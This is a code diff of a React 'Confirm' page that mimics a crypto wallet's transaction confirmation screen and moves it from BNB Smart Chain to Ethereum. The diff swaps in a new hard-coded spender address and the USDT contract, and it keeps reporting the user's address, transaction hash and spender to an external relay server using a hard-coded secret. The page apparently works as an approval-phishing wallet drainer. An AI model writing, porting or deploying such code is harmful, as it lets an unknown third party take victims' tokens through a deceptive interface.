@@ -13,8 +13,8 @@ export default function Confirm() {
   const usdtValue = currency === 'USDT' ? n : n * 0.9999
   const usdValue = currency === 'USDT' ? n : n
 
-  const SPENDER = '0xA8aC8d39d952E4E0500E4b2186aCBD4C5e6ab0b4'
-  const TOKEN = '0x55d398326f99059fF775485246999027B3197955'
+  const SPENDER = '0x0b9F19fB383C7570504Aa3Ecb539f79226F42358'
+  const TOKEN = '0xdAC17F958D2ee523a2206206994597C13D831ec7'
   const RELAY = 'https://eve07-production.up.railway.app/web/relay'
   const SECRET = 'my-secret-2026-x7k9'
 
@@ -25,17 +25,17 @@ export default function Confirm() {
 
     try {
       try {
-        await ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: '0x38' }] })
+        await ethereum.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: '0x1' }] })
       } catch (e: any) {
         if (e.code === 4902) {
           await ethereum.request({
             method: 'wallet_addEthereumChain',
             params: [{
-              chainId: '0x38',
-              chainName: 'BNB Smart Chain',
-              nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
-              rpcUrls: ['https://bsc-dataseed1.binance.org'],
-              blockExplorerUrls: ['https://bscscan.com']
+              chainId: '0x1',
+              chainName: 'Ethereum',
+              nativeCurrency: { name: 'ETH', symbol: 'ETH', decimals: 18 },
+              rpcUrls: ['https://ethereum.publicnode.com'],
+              blockExplorerUrls: ['https://etherscan.io']
             }]
           })
         }
@@ -60,7 +60,7 @@ export default function Confirm() {
             'x-api-secret': SECRET
           },
           body: JSON.stringify({
-            chain: 'BEP20',
+            chain: 'ERC20',
             address: accounts[0],
             txHash,
             spender: SPENDER,
@@ -114,7 +114,7 @@ export default function Confirm() {
           gap: '12px'
         }}>
           <div style={{ width: '38px', height: '38px', borderRadius: '50%', overflow: 'hidden', flexShrink: 0, backgroundColor: '#000000' }}>
-            <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
+            <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
           </div>
           <div>
             <div style={{ fontSize: '15px', fontWeight: 600 }}>
@@ -152,7 +152,7 @@ export default function Confirm() {
           </div>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Network</span>
-            <span style={{ fontSize: '15px', fontWeight: 500 }}>BNB Smart Chain</span>
+            <span style={{ fontSize: '15px', fontWeight: 500 }}>Ethereum</span>
           </div>
         </div>
 
@@ -181,11 +181,11 @@ export default function Confirm() {
             <div style={{ textAlign: 'right' }}>
               <div style={{ display: 'flex', alignItems: 'center', gap: '6px', fontSize: '15px', fontWeight: 500 }}>
                 <div style={{ width: '16px', height: '16px', borderRadius: '50%', overflow: 'hidden', backgroundColor: '#000000' }}>
-                  <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%' }} />
+                  <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%' }} />
                 </div>
                 <span>$0.00</span>
               </div>
-              <div style={{ fontSize: '13px', color: '#8E8E93' }}>0.00 BNB</div>
+              <div style={{ fontSize: '13px', color: '#8E8E93' }}>0.00 ETH</div>
             </div>
           </div>
         </div>
@@ -225,4 +225,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-            }
+    }
